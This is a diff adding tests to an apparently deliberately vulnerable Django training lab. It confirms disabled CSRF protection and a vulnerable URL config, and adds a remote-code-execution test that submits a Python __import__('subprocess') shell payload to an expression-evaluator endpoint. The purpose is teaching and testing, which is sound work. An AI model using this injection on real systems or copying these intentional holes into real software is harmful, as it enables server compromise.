@@ -19,6 +19,7 @@ class BrokenLabConfigurationTests(TestCase):
             vulnerable.DEMO_INTERNAL_API_TOKEN,
             "pb-demo-static-token-do-not-reuse",
         )
+        self.assertEqual(vulnerable.ROOT_URLCONF, "config.vulnerable_urls")
         self.assertNotIn(
             "django.middleware.csrf.CsrfViewMiddleware",
             vulnerable.MIDDLEWARE,
@@ -64,3 +65,28 @@ class BrokenLabIdorTests(TestCase):
         self.assertEqual(payload["title"], "Private owner playlist")
         self.assertEqual(payload["tracks"][0]["title"], "Private track")
         self.assertEqual(payload["tracks"][0]["artist"], "Private artist")
+
+
+@override_settings(ROOT_URLCONF="config.vulnerable_urls")
+class BrokenLabRceTests(TestCase):
+    def setUp(self):
+        user = get_user_model().objects.create_user(
+            username="lab-rce-user",
+            password="test-password",
+        )
+        self.client.force_login(user)
+
+    def test_expression_evaluator_executes_a_benign_os_command(self):
+        expression = (
+            "__import__('subprocess').run("
+            "['/bin/sh', '-c', 'printf LAB-RCE-OK'], "
+            "capture_output=True, text=True).stdout"
+        )
+
+        response = self.client.post(
+            "/_lab/rce/evaluate/",
+            {"expression": expression},
+        )
+
+        self.assertEqual(response.status_code, 200)
+        self.assertEqual(response.json()["result"], "LAB-RCE-OK")
